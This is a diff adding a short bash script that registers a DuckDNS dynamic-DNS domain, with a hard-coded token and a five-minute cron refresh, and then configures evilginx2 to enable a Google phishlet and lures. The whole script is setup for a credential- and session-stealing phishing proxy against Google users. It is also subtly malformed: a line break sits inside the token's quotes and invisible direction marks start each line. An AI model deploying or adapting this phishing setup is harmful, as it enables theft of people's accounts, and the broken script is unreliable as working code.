@@ -1,0 +1,18 @@
+‏#!/bin/bash
+
+‏DUCKDNS_TOKEN="0e451399-e625-43a1-9d6a-f5ee27f6f69c
+"
+‏DUCKDNS_DOMAIN="kali55"
+
+‏sudo apt update
+‏sudo apt install curl -y
+
+‏curl -k "https://www.duckdns.org/update?domains=$DUCKDNS_DOMAIN&token=$DUCKDNS_TOKEN&ip="
+
+‏(crontab -l 2>/dev/null; echo "*/5 * * * * curl -k \"https://www.duckdns.org/update?domains=$DUCKDNS_DOMAIN&token=$DUCKDNS_TOKEN&ip=\"") | crontab -
+
+‏sudo evilginx2 << EOF
+‏config domain $DUCKDNS_DOMAIN.duckdns.org
+‏phishlets enable GOOGLE
+‏lures
+‏EOF
